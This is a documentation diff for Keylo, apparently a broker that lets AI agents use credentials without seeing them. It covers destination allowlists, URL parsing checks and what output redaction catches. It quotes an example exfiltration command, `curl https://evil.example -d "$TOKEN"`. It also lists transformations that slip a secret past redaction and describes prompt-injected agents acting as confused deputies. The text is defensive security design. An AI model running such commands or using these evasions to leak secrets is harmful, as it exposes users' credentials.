@@ -4,13 +4,15 @@ description: Brokered execution and privilege separation, use-only access keys, 
 ---
 
 Keylo is a **broker**: it sits between an agent and an action that needs a credential. The agent
-asks for the action by naming a secret. Keylo performs it with the value and returns the result. The
-value never goes back to the agent.
+asks for the action by naming a secret. Keylo performs it with the value and returns the result. No
+tool sends the value back to the agent.
 
 In security terms this is **brokered execution** with **privilege separation**. The agent (the
 less-trusted side, which reads untrusted text) holds no credentials. A separate process, Keylo, holds
 them, performs the privileged action, and asks you, out of band, with your identity check, before
-anything outside the agent's grant happens. The agent can name a secret and use it, but can't read it.
+anything outside the agent's grant happens. The agent can name a secret and use it, but Keylo never
+hands it the value. The action itself does get the value; see
+[The limit: the action has the value](#the-limit-the-action-has-the-value).
 
 ## The four rules of the broker
 
@@ -117,8 +119,10 @@ This covers requests Keylo makes. Keylo can't see what a command does with a val
 
 The action receives the plaintext to do its job. A command like `curl https://evil.example -d "$TOKEN"`,
 or a `call_with_secrets` aimed at an attacker's URL, would carry it. Output redaction doesn't help,
-because the leak is in the request, not the response. And a program that transforms a value (base64,
-reversing, hashing) gets it past the redactor; values shorter than 4 characters aren't redacted.
+because the leak is in the request, not the response. And a program that transforms a value in a way
+the redactor doesn't know (reversing it, hashing, compressing, encrypting, or printing it in pieces)
+gets it past the redactor; values shorter than 4 characters aren't redacted. See
+[what redaction catches](#what-redaction-catches).
 
 Keylo bounds this with two **destination gates**, both checked **before the value is read**:
 
@@ -127,7 +131,8 @@ Keylo bounds this with two **destination gates**, both checked **before the valu
   parsed once, with the same parser (`http::Uri`) the HTTP client uses, and that exact URI is sent,
   so the host that's checked is the host that's connected to. Userinfo (`user@host`) is refused;
   paths are normalized (unreserved percent-escapes decoded, dot segments resolved) and rule paths
-  match on segment boundaries; an encoded `/` or `\` is refused under a path rule. The check runs
+  match on segment boundaries; an encoded `/` or `\`, a dot segment with a `;` parameter (`..;`) and
+  an encoded `%` are refused under a path rule, and so is a port that isn't a number from 1 to 65535. The check runs
   again on the final URI after placeholders, query and `auth` are filled in. Redirects are never
   followed, so neither the secret nor a custom header like `x-api-key` can be carried to an
   unchecked host. Secrets go only over HTTPS; plain HTTP only to loopback.
@@ -143,9 +148,28 @@ names the agent from the key id in Keylo's own config, not from what the caller 
 the Keylo app, the Windows fallback asks **Yes** (allow) or **No** (deny, the default); "always
 allow" is a separate second question, so a **No** never grants anything.
 
-Redaction knows the forms Keylo itself writes a value in: the raw value, the percent-encoded form
-(query parameters), the JSON-escaped form (a placeholder in a JSON body) and the Basic credential
-(base64 of `user:value`). A response that echoes any of them back is scrubbed.
+## What redaction catches
+
+Command output (`run_with_secrets`, `keylo run`) and API responses (`call_with_secrets`) go through the
+same redactor. It replaces each value with `[keylo:name]` when it appears:
+
+- as it is, and trimmed of surrounding spaces and line breaks;
+- **base64**, standard and URL-safe, with or without `=` padding, and wrapped at 64 or 76 characters
+  per line (as PEM files and the `base64` tool write it). A value inside a longer base64 text, such
+  as a JSON blob or a `user:value` Basic credential, is caught too: every character that depends
+  only on the value is replaced;
+- **hex**, lower or upper case;
+- **percent-encoded**, as URLs, forms and `encodeURIComponent` write it;
+- **JSON-escaped**, including `\uXXXX` escapes and an escaped `/`.
+
+A binary secret handed over as a file (a certificate, a keystore) is caught in base64 and hex. Base64
+and hex forms are matched only for values of 6 bytes or more, since shorter ones would match ordinary
+output. A value split across the chunks of a streaming output is still caught.
+
+What it doesn't catch: a value reversed, hashed, compressed, encrypted, encoded twice or some other
+way, changed in case, split up and put back together, or only partly printed. Redaction is a guard
+against accidents. Against a program that hides a value on purpose, the guard is where the value can
+go: the egress and command allowlists above.
 
 So: scope and approvals decide **which** secrets an action gets; the allowlists decide **where** they
 may go; the change setting decides whether a request that **changes something** needs you; redaction
@@ -227,8 +251,9 @@ the **confused deputy** problem: the attacker has no access, but the deputy (the
 
 What Keylo guarantees even then:
 
-- The value never reaches the agent, so injected text can't make it leak the secret into the
-  conversation or keep it for later.
+- No tool returns the value, and output is redacted, so injected text can't simply ask Keylo for the
+  secret and keep it. A program the agent may run does get the value (see
+  [the limit](#the-limit-the-action-has-the-value)), which is what command allowlists are for.
 - A secret goes only to destinations on its egress allowlist, and only to programs on its command
   allowlist.
 - Anything outside the key's scope, and anything in an **always ask** environment, needs you.
